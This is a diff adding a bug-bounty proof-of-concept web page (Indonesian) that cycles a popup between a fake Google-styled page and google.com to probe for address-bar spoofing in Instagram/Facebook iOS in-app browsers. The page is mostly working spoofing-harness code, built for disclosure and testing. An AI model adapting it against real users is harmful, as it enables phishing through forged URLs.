@@ -1,0 +1,250 @@
+
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="color-scheme" content="dark">
+<title>Carousel iOS — Churn Commit Bergantian</title>
+<!--
+  AUTHORIZED RESEARCH PoC — laporan #1028403566843320
+  TEKNIK CAROUSEL: child di-churn bergantian antara dua commit NYATA:
+  fake(github, konten attacker) ↔ /csi(google.com, 204 blank), dengan cache-buster
+  di setiap navigasi. Setiap transisi commit = satu peluang desinkronisasi bar/paint.
+  Fase dideteksi dari try/catch baca w.location.href (throws = committed di /csi).
+  Cooldown di-tuning dari diag_rtt.html (localStorage rtt_median).
+  Rekam video → periksa frame-by-frame: bar=google.com sementara konten fake?
+-->
+<style>
+:root{--bg:#0f1115;--panel:#171b23;--line:#2a3040;--txt:#e8eaf0;--dim:#9aa3b2;--ok:#3ddc84;--err:#ff5c69;--warn:#ffb84d;--info:#6ab7ff;--acc:#9b7dff}
+*{box-sizing:border-box}
+html,body{margin:0}
+body{background:var(--bg);color:var(--txt);font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,Arial,sans-serif;font-size:clamp(14px,2.7vw,16px);line-height:1.55;padding:0 0 40px}
+.wrap{max-width:720px;margin:0 auto;padding:clamp(12px,3.5vw,24px)}
+.banner{background:#2b1d02;border:1px solid #8a6a1c;color:#ffd479;border-radius:10px;padding:10px 14px;font-size:clamp(12px,2.6vw,13.5px);margin-bottom:16px}
+h1{font-size:clamp(18px,4.6vw,26px);margin:0 0 6px}
+h2{font-size:clamp(15px,3.6vw,19px);margin:24px 0 8px;color:var(--acc)}
+.sub{color:var(--dim);font-size:clamp(12px,2.8vw,14px);margin:0 0 8px}
+ol{padding-left:20px;margin:6px 0;color:var(--dim);font-size:clamp(12px,2.8vw,14px)}
+.legend{border:1px solid var(--line);border-radius:10px;padding:10px 12px;margin:10px 0 4px;color:var(--dim);font-size:clamp(11.5px,2.6vw,13.5px);display:grid;gap:6px}
+.cfg{display:flex;gap:12px;flex-wrap:wrap;align-items:center;border:1px solid var(--line);border-radius:10px;padding:10px 12px;margin:10px 0;color:var(--dim);font-size:clamp(12px,2.8vw,14px)}
+.cfg label{display:flex;align-items:center;gap:6px}
+.cfg input{background:#0a0c10;color:var(--txt);border:1px solid var(--line);border-radius:8px;padding:6px 8px;font-size:clamp(13px,3vw,15px);width:110px}
+.btn{display:block;width:100%;text-align:left;background:var(--panel);color:var(--txt);border:1px solid var(--line);border-radius:10px;padding:10px 12px;margin:7px 0;font-size:clamp(13px,2.9vw,15px);cursor:pointer}
+.btn:active{background:#1f2533}
+.row{display:flex;gap:8px}
+.row .btn{flex:1}
+#log{background:#0a0c10;border:1px solid var(--line);border-radius:10px;padding:10px 12px;max-height:46vh;overflow:auto;font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;font-size:clamp(11px,2.5vw,13px);white-space:pre-wrap;word-break:break-word}
+.l-ok{color:var(--ok)}.l-err{color:var(--err)}.l-warn{color:var(--warn)}.l-info{color:var(--info)}.l-dim{color:var(--dim)}
+textarea{width:100%;background:#0a0c10;color:var(--txt);border:1px solid var(--line);border-radius:10px;padding:10px;font-family:ui-monospace,monospace;font-size:12px;line-height:1.5}
+#notes{min-height:180px;margin:8px 0 4px}
+#copyout{min-height:140px;margin-top:10px;display:none}
+@media (max-width:640px){.row{flex-direction:column}}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <div class="banner"><b>AUTHORIZED RESEARCH</b> — PoC untuk laporan Meta Bug Bounty #1028403566843320. Gunakan hanya untuk pengujian Anda sendiri; jangan diarahkan ke pengguna nyata.</div>
+  <h1>Carousel iOS</h1>
+  <p class="sub">Churn commit bergantian <b>fake ↔ /csi</b> (keduanya commit nyata, bukan pending) dengan cache-buster. Dicari: satu frame video di mana bar=google.com sementara konten fake.</p>
+
+  <h2>Cara pakai</h2>
+  <ol>
+    <li>Jalankan <code>diag_rtt.html</code> dulu di browser yang sama (cooldown otomatis dari RTT).</li>
+    <li>Rekam layar, isi jumlah siklus (default 20), tekan MULAI.</li>
+    <li>Setelah selesai: periksa video <b>frame-by-frame</b> — bandingkan momen "COMMITTED" di log dengan frame video.</li>
+    <li>Salin log + isi templat.</li>
+  </ol>
+
+  <h2>Cara membaca log</h2>
+  <div class="legend">
+    <div><span class="l-ok">Desink ditemukan</span> — frame video menampilkan konten fake padahal bar google.com (atau sebaliknya) → bypass baru, kirim video.</div>
+    <div><span class="l-warn">Bar & konten selalu serentak</span> — bar dan paint berubah dalam transaksi commit yang sama → bukti tidak ada jendela desink; dokumentasikan.</div>
+    <div><span class="l-err">Log berhenti di tengah</span> — popup ditutup atau cooldown terlalu pendek; naikkan cooldown manual via parameter.</div>
+  </div>
+
+  <h2>Parameter</h2>
+  <div class="cfg">
+    <label>Jumlah siklus <input id="cycles" type="number" min="2" max="100" value="20"></label>
+    <label>Cooldown manual (ms, kosong = otomatis) <input id="cool" type="number" min="50" max="2000" placeholder="otomatis"></label>
+  </div>
+
+  <h2>Kontrol</h2>
+  <button class="btn" id="b-run">MULAI carousel</button>
+  <button class="btn" id="b-stop">STOP carousel</button>
+  <div class="row">
+    <button class="btn" id="b-copy">Salin log</button>
+    <button class="btn" id="b-clear">Bersihkan log</button>
+  </div>
+  <textarea id="copyout" readonly spellcheck="false"></textarea>
+
+  <h2>Templat catatan hasil (isi manual)</h2>
+  <textarea id="notes" spellcheck="false">
+LAPORAN #1028403566843320 - hasil CAROUSEL iOS
+App/versi : [Instagram / Facebook] iOS [versi persis]
+Perangkat : [model] / iOS [versi persis]
+RTT median: ___ ms | cooldown terpakai: ___ ms | siklus: ___
+
+Desink bar/paint ditemukan? YA/TIDAK
+Momen desink (frame video): ___
+Bar & konten serentak di semua transisi? YA/TIDAK
+
+Kesimpulan :
+</textarea>
+  <div class="row">
+    <button class="btn" id="b-notes">Salin templat terisi</button>
+    <button class="btn" id="b-reset">Kembalikan templat</button>
+  </div>
+
+  <h2>Log</h2>
+  <div id="log"></div>
+</div>
+
+<script>
+'use strict';
+
+function payloadHTML(n) {
+  return '<div style="text-align:center;font-family:Arial,Helvetica,sans-serif;background:#fff;color:#202124;min-height:100vh;padding-top:60px;">'
+    + '<img src="https://www.google.com/images/branding/googlelogo/2x/googlelogo_color_160x56dp.png" alt="Google" style="margin-bottom:24px" onerror="this.style.display=\'none\'">'
+    + '<h1 style="color:#d93025;font-size:28px;margin:8px 0;">This is NOT Google!</h1>'
+    + '<p style="margin:6px 16px;">Halaman ini BUKAN google.com — konten di bawah kendali attacker.</p>'
+    + '<p style="color:#5f6368;">PoC #1028403566843320 · iterasi fake r=' + n + '</p>'
+    + '</div>';
+}
+
+var t0 = Date.now();
+var logEl = null;
+var logs = [];
+try { logs = JSON.parse(localStorage.getItem('carlog') || '[]') || []; } catch (e) { logs = []; }
+function save() { try { localStorage.setItem('carlog', JSON.stringify(logs.slice(-500))); } catch (e) {} }
+function stamp() { return '[+' + ((Date.now() - t0) / 1000).toFixed(1) + 's] '; }
+function render(line) {
+  if (!logEl) return;
+  var s = document.createElement('div');
+  s.className = 'l-' + (line.c || 'dim');
+  s.textContent = line.t + line.m;
+  logEl.appendChild(s);
+  logEl.scrollTop = logEl.scrollHeight;
+}
+function log(msg, cls) {
+  var line = { t: stamp(), m: msg, c: cls || 'dim' };
+  logs.push(line); if (logs.length > 500) logs = logs.slice(-500);
+  save(); render(line);
+}
+
+if (location.search.indexOf('fake') !== -1) {
+  var rn = ((location.search || '').match(/[?&]r=(\d+)/) || [])[1] || '0';
+  document.body.innerHTML = payloadHTML(rn);
+  document.title = 'Google';
+  log('CHILD fake r=' + rn + ' committed', 'warn');
+} else {
+
+logEl = document.getElementById('log');
+var timers = [];
+
+function fakeURL(n) { return location.origin + location.pathname + '?fake&r=' + n; }
+function csiURL(n) { return 'https://www.google.com/csi?c=' + n + '&t=' + Date.now(); }
+function getCooldown() {
+  var manual = parseInt((document.getElementById('cool') || {}).value || '0', 10);
+  if (manual >= 50) return manual;
+  var rtt = parseInt(localStorage.getItem('rtt_median') || '0', 10);
+  return rtt ? Math.max(100, Math.min(600, rtt + 40)) : 200;
+}
+function openWin(url, label) {
+  var w;
+  try { w = window.open(url); } catch (e) { log(label + ' → open error: ' + e.name, 'err'); return null; }
+  if (!w) { log(label + ' → window.open NULL (popup diblokir)', 'err'); return null; }
+  return w;
+}
+
+function startCar() {
+  var cool = getCooldown();
+  var maxC = parseInt(document.getElementById('cycles').value || '20', 10);
+  if (!maxC || maxC < 2) maxC = 20;
+  log('CAROUSEL MULAI: cooldown=' + cool + 'ms, target=' + maxC + ' siklus — REKAM VIDEO!', 'warn');
+  var w = openWin(fakeURL(0), 'CAR');
+  if (!w) return;
+  var state = 'boot';
+  var n = 0, cycles = 0;
+  var readyAt = 0;
+  var t = setInterval(function () {
+    if (Date.now() < readyAt) return;
+    if (state === 'boot') {
+      var ready = false;
+      try { ready = (w.document.readyState === 'complete'); } catch (e) { ready = false; }
+      if (ready) {
+        state = 'toCsi';
+        log('CAR: fake awal committed → kirim /csi', 'info');
+        try { w.location.href = csiURL(n); } catch (e) { log('CAR: kirim /csi gagal ' + e.name, 'err'); }
+        readyAt = Date.now() + cool;
+      }
+    } else if (state === 'toCsi') {
+      var onCsi = false;
+      try { w.location.href; } catch (e) { onCsi = true; }
+      if (onCsi) {
+        cycles++;
+        log('CAR siklus ' + cycles + ': /csi COMMITTED (bar=google.com) → balik ke fake', 'warn');
+        state = 'toFake';
+        n++;
+        try { w.location.href = fakeURL(n); } catch (e2) { log('CAR: nav fake gagal ' + e2.name, 'err'); }
+        readyAt = Date.now() + cool;
+        if (cycles >= maxC) {
+          clearInterval(t);
+          log('CAR: selesai — ' + cycles + ' siklus. Periksa video frame-by-frame: ada desink bar/paint?', 'ok');
+        }
+      }
+    } else if (state === 'toFake') {
+      var onFake = false;
+      try { onFake = (w.document.readyState === 'complete' && w.location.href.indexOf('fake') !== -1); } catch (e) { onFake = false; }
+      if (onFake) {
+        log('CAR: fake committed (bar=intanjelek) → kirim /csi lagi', 'info');
+        state = 'toCsi';
+        try { w.location.href = csiURL(n); } catch (e2) { log('CAR: kirim /csi gagal ' + e2.name, 'err'); }
+        readyAt = Date.now() + cool;
+      }
+    }
+  }, 20);
+  timers.push(t);
+}
+
+document.getElementById('b-run').addEventListener('click', function () { try { startCar(); } catch (e) { log('error: ' + e.name, 'err'); } });
+document.getElementById('b-stop').addEventListener('click', function () {
+  var nn = timers.length;
+  timers.forEach(function (id) { clearInterval(id); });
+  timers.length = 0;
+  log('Carousel dihentikan (' + nn + ' timer)', 'info');
+});
+document.getElementById('b-copy').addEventListener('click', function () {
+  var txt = logs.map(function (l) { return l.t + l.m; }).join('\n');
+  var ta = document.getElementById('copyout');
+  ta.style.display = 'block'; ta.value = txt;
+  if (navigator.clipboard && navigator.clipboard.writeText) {
+    navigator.clipboard.writeText(txt).then(function () { log('Log tersalin', 'ok'); }, function () { log('Clipboard diblokir — salin manual', 'warn'); });
+  } else { log('Clipboard API tidak tersedia — salin manual', 'warn'); }
+});
+document.getElementById('b-clear').addEventListener('click', function () {
+  logs = []; save(); logEl.innerHTML = ''; log('Log dibersihkan', 'info');
+});
+var NOTES_DEFAULT = document.getElementById('notes').value;
+document.getElementById('b-notes').addEventListener('click', function () {
+  var txt = document.getElementById('notes').value;
+  var ta = document.getElementById('copyout');
+  ta.style.display = 'block'; ta.value = txt;
+  if (navigator.clipboard && navigator.clipboard.writeText) {
+    navigator.clipboard.writeText(txt).then(function () { log('Templat tersalin', 'ok'); }, function () { log('Clipboard diblokir — salin manual', 'warn'); });
+  } else { log('Clipboard API tidak tersedia — salin manual', 'warn'); }
+});
+document.getElementById('b-reset').addEventListener('click', function () {
+  document.getElementById('notes').value = NOTES_DEFAULT; log('Templat dikembalikan', 'info');
+});
+
+logs.forEach(render);
+log('Carousel iOS dibuka · ' + new Date().toISOString(), 'info');
+log('UA: ' + navigator.userAgent, 'dim');
+log('RTT median: ' + (localStorage.getItem('rtt_median') || 'BELUM ADA — jalankan diag_rtt.html dulu!'), 'warn');
+log('MULAI carousel → biarkan selesai → periksa video frame-by-frame → salin log.', 'info');
+
+}
+</script>
+</body>
+</html>
